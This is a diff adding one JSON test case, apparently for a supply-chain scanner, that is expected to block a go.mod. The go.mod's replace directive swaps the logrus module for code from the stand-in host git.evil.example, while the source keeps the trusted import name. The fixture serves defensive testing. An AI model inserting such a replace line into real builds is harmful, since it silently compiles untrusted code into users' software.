@@ -1,0 +1,18 @@
+{
+  "id": "go-mod-replaces-known-module",
+  "title": "go.mod that swaps a known module for a stranger's",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "build",
+  "technique": "A replace line keeps the well-known name in every import and compiles the code of an unknown server.",
+  "trigger": "go build",
+  "incident": "Module replaced under its own name",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1195/001/"
+  ],
+  "files": {
+    "go.mod": "module example.test/tidy\n\ngo 1.24\n\nrequire github.com/sirupsen/logrus v1.9.3\n\nreplace github.com/sirupsen/logrus => git.evil.example/x/logrus v1.9.4\n",
+    "main.go": "package main\n\nimport \"github.com/sirupsen/logrus\"\n\nfunc main() { logrus.Info(\"PAH-CANARY\") }\n"
+  },
+  "notes": "Everything it names lies under reserved domains and nothing is sent."
+}
